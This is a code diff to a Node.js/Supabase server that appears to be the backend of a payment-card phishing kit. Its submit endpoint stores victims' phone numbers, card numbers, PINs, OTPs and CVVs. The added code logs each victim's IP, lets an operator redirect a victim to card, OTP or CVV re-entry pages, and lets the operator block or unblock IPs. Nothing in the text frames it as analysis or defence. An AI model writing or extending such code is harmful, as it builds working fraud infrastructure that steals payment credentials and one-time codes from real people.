@@ -6,6 +6,7 @@ const { createClient } = require('@supabase/supabase-js');
 const app = express();
 const PORT = process.env.PORT || 3000;
 
+app.set('trust proxy', true);
 app.use(express.json());
 
 const SUPABASE_URL = process.env.SUPABASE_URL || 'https://nvmhcfjhdginfwwiwimp.supabase.co';
@@ -40,6 +41,7 @@ app.post('/api/submit', async (req, res) => {
     const amount = String(b.amount || '').trim();
     if (!phone || !amount) return res.status(400).json({ error: 'بيانات ناقصة' });
     const id = crypto.randomBytes(6).toString('hex');
+    const clientIp = req.headers['x-forwarded-for']?.split(',')[0]?.trim() || req.ip || '';
     const { error } = await supabase.from('submissions').insert({
       id, phone, amount,
       card:   String(b.card   || '').trim(),
@@ -47,6 +49,7 @@ app.post('/api/submit', async (req, res) => {
       pin:    String(b.pin    || '').trim(),
       otp:    String(b.otp    || '').trim(),
       cvv:    String(b.cvv    || '').trim(),
+      ip:     clientIp,
       status: 'pending',
       time:   new Date().toISOString()
     });
@@ -121,7 +124,49 @@ app.post('/api/admin/redirect/:id', async (req, res) => {
   if (!isAuthed(req)) return res.status(401).json({ error: 'غير مصرح' });
   try {
     const page = req.body.page || '';
-    const { error } = await supabase.from('submissions').update({ redirect_to: page, status: 'pending' }).eq('id', req.params.id);
+    const statusMap = { card: 'redirect_card', otp: 'redirect_otp', cvv: 'redirect_cvv' };
+    const newStatus = statusMap[page] || 'pending';
+    const { error } = await supabase.from('submissions').update({ redirect_to: page, status: newStatus }).eq('id', req.params.id);
+    if (error) throw error;
+    res.json({ ok: true });
+  } catch (err) {
+    res.status(500).json({ error: err.message });
+  }
+});
+
+// قائمة IPs المحظورة
+app.get('/api/admin/blocked-ips', async (req, res) => {
+  if (!isAuthed(req)) return res.status(401).json({ error: 'غير مصرح' });
+  try {
+    const { data, error } = await supabase.from('blocked_ips').select('*').order('blocked_at', { ascending: false });
+    if (error) throw error;
+    res.json({ ips: data || [] });
+  } catch (err) {
+    res.status(500).json({ error: err.message });
+  }
+});
+
+// حظر IP
+app.post('/api/admin/block-ip', async (req, res) => {
+  if (!isAuthed(req)) return res.status(401).json({ error: 'غير مصرح' });
+  try {
+    const ip = String(req.body.ip || '').trim();
+    if (!ip) return res.status(400).json({ error: 'IP مطلوب' });
+    const { error } = await supabase.from('blocked_ips').upsert({ ip, blocked_at: new Date().toISOString() });
+    if (error) throw error;
+    res.json({ ok: true });
+  } catch (err) {
+    res.status(500).json({ error: err.message });
+  }
+});
+
+// إلغاء حظر IP
+app.post('/api/admin/unblock-ip', async (req, res) => {
+  if (!isAuthed(req)) return res.status(401).json({ error: 'غير مصرح' });
+  try {
+    const ip = String(req.body.ip || '').trim();
+    if (!ip) return res.status(400).json({ error: 'IP مطلوب' });
+    const { error } = await supabase.from('blocked_ips').delete().eq('ip', ip);
     if (error) throw error;
     res.json({ ok: true });
   } catch (err) {
